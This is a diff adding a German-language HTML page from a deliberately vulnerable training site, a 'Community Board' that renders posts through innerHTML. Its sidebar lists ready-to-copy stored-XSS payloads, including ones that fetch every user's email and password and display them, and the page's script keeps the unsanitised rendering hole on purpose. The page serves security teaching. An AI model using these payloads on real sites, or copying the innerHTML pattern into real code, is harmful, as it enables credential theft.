@@ -1,0 +1,239 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Community Board – CyberVault Academy</title>
+  <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+  <div class="scanline"></div>
+  <canvas id="particles" style="opacity:0.2;"></canvas>
+
+  <nav class="navbar">
+    <a href="/" class="nav-logo">
+      <svg viewBox="0 0 28 28" fill="none"><path d="M14 2L4 7v8c0 5.55 4.3 10.74 10 12 5.7-1.26 10-6.45 10-12V7L14 2z" fill="rgba(0,212,255,0.15)" stroke="#00d4ff" stroke-width="1.5"/><path d="M10 13.5l2.5 2.5 5-5" stroke="#00d4ff" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      CyberVault Academy
+    </a>
+    <ul class="nav-links">
+      <li><a href="/">🏠 Home</a></li>
+      <li><a href="/dashboard.html">📊 Dashboard</a></li>
+      <li><a href="/board.html" class="active">💬 Board</a></li>
+      <li><a href="/grades.html">📋 Noten</a></li>
+      <li><a href="/challenges.html">🎯 Challenges</a></li>
+      <li><a href="/admin.html" class="admin-link">🔐 Admin</a></li>
+    </ul>
+    <div class="nav-auth">
+      <span class="nav-user" id="navUser" style="display:none;"></span>
+      <button class="btn btn-ghost btn-sm" id="navLogout" onclick="logout()">Abmelden</button>
+    </div>
+  </nav>
+
+  <div class="main-layout">
+    <aside class="sidebar">
+      <div class="sidebar-section">
+        <div class="sidebar-label">Navigation</div>
+        <a href="/dashboard.html" class="sidebar-link"><span>📊</span> Dashboard</a>
+        <a href="/board.html" class="sidebar-link active"><span>💬</span> Community Board</a>
+        <a href="/grades.html" class="sidebar-link"><span>📋</span> Meine Noten</a>
+        <a href="/challenges.html" class="sidebar-link"><span>🎯</span> Challenges</a>
+        <a href="/admin.html" class="sidebar-link" style="color:var(--orange);"><span>🔐</span> Admin Panel</a>
+      </div>
+      <div class="sidebar-section">
+        <div class="sidebar-label" style="color:var(--red);">⚠️ XSS-Payloads</div>
+
+        <!-- Payload 1 -->
+        <div style="padding:8px 10px; background:var(--bg3); border-radius:8px; margin-bottom:8px;">
+          <div style="font-size:0.68rem; color:var(--green); font-weight:700; margin-bottom:4px;">✅ Payload 1 – einfacher Test</div>
+          <code id="p1" style="font-size:0.7rem; color:var(--red); font-family:'Fira Code',monospace; word-break:break-all; user-select:all;">&lt;img src=x onerror="alert('XSS!')"&gt;</code>
+          <button onclick="copyPayload('p1')" style="display:block; margin-top:6px; font-size:0.65rem; padding:3px 8px; background:var(--bg4); color:var(--text2); border:1px solid var(--border); border-radius:4px; cursor:pointer; width:100%;">📋 Kopieren</button>
+        </div>
+
+        <!-- Payload 2 -->
+        <div style="padding:8px 10px; background:var(--bg3); border-radius:8px; margin-bottom:8px;">
+          <div style="font-size:0.68rem; color:var(--green); font-weight:700; margin-bottom:4px;">✅ Payload 2 – Admin-PW stehlen</div>
+          <div style="font-size:0.65rem; color:var(--text3); margin-bottom:3px;">Index 0 = Admin · 1 = Max · 2 = Anna</div>
+          <code id="p2" style="font-size:0.68rem; color:var(--red); font-family:'Fira Code',monospace; word-break:break-all; user-select:all;">&lt;img src=x onerror="fetch('/api/users').then(r=&gt;r.json()).then(d=&gt;alert(d.users[0].password))"&gt;</code>
+          <button onclick="copyPayload('p2')" style="display:block; margin-top:6px; font-size:0.65rem; padding:3px 8px; background:var(--bg4); color:var(--text2); border:1px solid var(--border); border-radius:4px; cursor:pointer; width:100%;">📋 Kopieren</button>
+        </div>
+
+        <!-- Payload 3 – console.log statt alert (Chrome-Popup-Problem umgehen) -->
+        <div style="padding:8px 10px; background:var(--bg3); border-radius:8px; margin-bottom:8px;">
+          <div style="font-size:0.68rem; color:var(--cyan); font-weight:700; margin-bottom:4px;">🔵 Payload 3 – alle PWs in Konsole</div>
+          <div style="font-size:0.65rem; color:var(--text3); margin-bottom:3px;">Falls Chrome alert() blockiert → F12 Console</div>
+          <code id="p3" style="font-size:0.68rem; color:var(--cyan); font-family:'Fira Code',monospace; word-break:break-all; user-select:all;">&lt;img src=x onerror="fetch('/api/users').then(r=&gt;r.json()).then(d=&gt;d.users.forEach(u=&gt;console.log(u.email,u.password)))"&gt;</code>
+          <button onclick="copyPayload('p3')" style="display:block; margin-top:6px; font-size:0.65rem; padding:3px 8px; background:var(--bg4); color:var(--text2); border:1px solid var(--border); border-radius:4px; cursor:pointer; width:100%;">📋 Kopieren</button>
+        </div>
+
+        <!-- Payload 4 – sichtbar in der Seite injizieren -->
+        <div style="padding:8px 10px; background:var(--bg3); border-radius:8px;">
+          <div style="font-size:0.68rem; color:var(--orange); font-weight:700; margin-bottom:4px;">🟠 Payload 4 – Passwörter sichtbar einfügen</div>
+          <div style="font-size:0.65rem; color:var(--text3); margin-bottom:3px;">Kein alert nötig – erscheint direkt auf der Seite!</div>
+          <code id="p4" style="font-size:0.68rem; color:var(--orange); font-family:'Fira Code',monospace; word-break:break-all; user-select:all;">&lt;img src=x onerror="fetch('/api/users').then(r=&gt;r.json()).then(d=&gt;{this.insertAdjacentHTML('afterend','&lt;div style=background:red;color:white;padding:10px&gt;'+d.users.map(u=&gt;u.email+': '+u.password).join('&lt;br&gt;')+'&lt;/div&gt;')})"&gt;</code>
+          <button onclick="copyPayload('p4')" style="display:block; margin-top:6px; font-size:0.65rem; padding:3px 8px; background:var(--bg4); color:var(--text2); border:1px solid var(--border); border-radius:4px; cursor:pointer; width:100%;">📋 Kopieren</button>
+        </div>
+
+        <div style="padding:8px 10px; margin-top:6px; background:rgba(255,68,68,0.06); border-radius:8px; border:1px solid rgba(255,68,68,0.2);">
+          <div style="font-size:0.68rem; color:var(--red); font-weight:700;">⚠️ Häufige Fehler:</div>
+          <div style="font-size:0.65rem; color:var(--text3); line-height:1.6; margin-top:4px;">
+            • Index &gt;4 → kein User vorhanden<br>
+            • Zeilenumbruch im Code → JS-Fehler<br>
+            • Chrome popups blockiert → Konsole (F12) nutzen
+          </div>
+        </div>
+      </div>
+    </aside>
+
+    <main class="page-content">
+      <div class="page-header">
+        <div style="display:flex; align-items:center; gap:12px;">
+          <h1 class="page-title">💬 Community Board</h1>
+          <span class="vuln-badge red">XSS VULNERABLE</span>
+        </div>
+        <p class="page-subtitle">Nachrichten werden ohne Bereinigung als HTML gerendert</p>
+      </div>
+
+      <div class="alert alert-danger" style="margin-bottom:16px;">
+        <span>🚨</span>
+        <div>
+          <strong>Sicherheitslücke #3: Cross-Site Scripting (XSS)</strong><br>
+          Nachrichten werden mit <code style="font-family:'Fira Code',monospace; color:#fff;">innerHTML</code> eingefügt — HTML und JavaScript werden direkt ausgeführt.
+        </div>
+      </div>
+
+      <!-- Häufige Fehler Erklärung -->
+      <div class="card" style="margin-bottom:20px; padding:16px; border-color:rgba(255,136,0,0.3); background:rgba(255,136,0,0.04);">
+        <div style="font-size:0.85rem; font-weight:700; color:var(--orange); margin-bottom:10px;">⚠️ Warum funktioniert mein Payload nicht? — Die 3 häufigen Fehler</div>
+        <div style="display:grid; gap:8px;">
+          <div style="padding:10px 12px; background:var(--bg3); border-radius:6px; font-size:0.82rem;">
+            <span style="color:var(--red); font-weight:700;">Fehler 1:</span> <strong>Falscher Index</strong> — Es gibt nur 5 Nutzer (Index 0–4). <code style="font-family:'Fira Code',monospace; font-size:0.78rem; color:var(--red);">d.users[5]</code> bis <code style="font-family:'Fira Code',monospace; font-size:0.78rem; color:var(--red);">d.users[7]</code> = <strong>undefined</strong> → TypeError, kein Alert.
+          </div>
+          <div style="padding:10px 12px; background:var(--bg3); border-radius:6px; font-size:0.82rem;">
+            <span style="color:var(--red); font-weight:700;">Fehler 2:</span> <strong>Zeilenumbruch im Code</strong> — Wenn du beim Tippen <kbd>Enter</kbd> drückst, bricht der JavaScript-Code. Payload muss auf <strong>einer einzigen Zeile</strong> stehen.
+          </div>
+          <div style="padding:10px 12px; background:var(--bg3); border-radius:6px; font-size:0.82rem;">
+            <span style="color:var(--orange); font-weight:700;">Fehler 3:</span> <strong>Chrome blockiert alert()</strong> — Chrome blendet nach mehreren Fehlversuchen das Banner <em>„Seite darf keine weiteren Dialoge erstellen"</em> ein. Lösung: Seite neu laden <strong>oder</strong> Payload 3 nutzen → gibt alles in die Konsole (F12) aus.
+          </div>
+        </div>
+      </div>
+
+      <!-- Nachricht posten -->
+      <div class="card" style="margin-bottom:24px;">
+        <div class="card-title" style="margin-bottom:16px;">✏️ Neue Nachricht</div>
+        <div class="form-group">
+          <label class="form-label">Autor</label>
+          <input type="text" id="authorInput" class="form-input" placeholder="Dein Name" style="max-width:300px;">
+        </div>
+        <div class="form-group">
+          <label class="form-label">Nachricht</label>
+          <textarea id="messageInput" class="form-textarea" placeholder="Schreibe etwas... oder probiere: &lt;img src=x onerror=&quot;alert('XSS!')&quot;&gt;"></textarea>
+          <div style="font-size:0.72rem; color:var(--text3); margin-top:6px;">
+            ⚠️ Keine Eingabebereinigung — HTML und JavaScript werden ausgeführt!
+          </div>
+        </div>
+        <button class="btn btn-primary" onclick="postMessage()" id="postBtn">Nachricht senden</button>
+      </div>
+
+      <!-- Nachrichten-Liste -->
+      <div id="messagesList"></div>
+
+      <div style="text-align:center; margin-top:16px;">
+        <button class="btn btn-ghost btn-sm" onclick="loadMessages()">🔄 Aktualisieren</button>
+        <a href="/api/messages" target="_blank" class="btn btn-ghost btn-sm">📋 Rohdaten (JSON)</a>
+      </div>
+    </main>
+  </div>
+
+  <script src="/js/particles.js"></script>
+  <script src="/js/auth.js"></script>
+  <script>
+    new ParticleNetwork('particles');
+
+    // Kopier-Helfer für Payloads in der Sidebar
+    function copyPayload(id) {
+      const el = document.getElementById(id);
+      // innerHTML dekodieren → der echte Text (mit < > statt &lt; &gt;)
+      const tmp = document.createElement('textarea');
+      tmp.innerHTML = el.innerHTML;
+      const text = tmp.value;
+
+      navigator.clipboard.writeText(text).then(() => {
+        document.getElementById('messageInput').value = text;
+        document.getElementById('messageInput').focus();
+        document.getElementById('messageInput').style.borderColor = 'var(--green)';
+        setTimeout(() => document.getElementById('messageInput').style.borderColor = '', 1500);
+      }).catch(() => {
+        // Fallback: manuell markieren
+        const range = document.createRange();
+        range.selectNodeContents(el);
+        window.getSelection().removeAllRanges();
+        window.getSelection().addRange(range);
+      });
+    }
+
+    const user = getUser();
+    if (user) {
+      document.getElementById('authorInput').value = user.name;
+    }
+
+    async function loadMessages() {
+      try {
+        const res = await fetch('/api/messages');
+        const messages = await res.json();
+        const container = document.getElementById('messagesList');
+
+        if (!messages.length) {
+          container.innerHTML = '<div class="alert alert-info">Noch keine Nachrichten. Sei der Erste!</div>';
+          return;
+        }
+
+        // ⚠️ SICHERHEITSLÜCKE #3: innerHTML – XSS ist möglich!
+        // Richtig wäre: textContent oder DOMPurify verwenden
+        container.innerHTML = messages.map(msg => `
+          <div class="message-item">
+            <div class="message-author">
+              ${msg.author}
+              <span class="message-time">${new Date(msg.timestamp).toLocaleString('de-DE')}</span>
+            </div>
+            <div class="message-content">${msg.content}</div>
+          </div>
+        `).join('');
+        // ⚠️ msg.content wird direkt als HTML eingefügt!
+      } catch(e) {
+        console.error('Fehler beim Laden:', e);
+      }
+    }
+
+    async function postMessage() {
+      const content = document.getElementById('messageInput').value.trim();
+      const author = document.getElementById('authorInput').value.trim() || 'Anonym';
+
+      if (!content) {
+        alert('Bitte eine Nachricht eingeben!');
+        return;
+      }
+
+      const btn = document.getElementById('postBtn');
+      btn.disabled = true;
+      btn.textContent = 'Sende...';
+
+      try {
+        await fetch('/api/messages', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ content, author })
+        });
+        document.getElementById('messageInput').value = '';
+        loadMessages();
+      } catch(e) {
+        alert('Fehler beim Senden: ' + e.message);
+      } finally {
+        btn.disabled = false;
+        btn.textContent = 'Nachricht senden';
+      }
+    }
+
+    loadMessages();
+  </script>
+</body>
+</html>
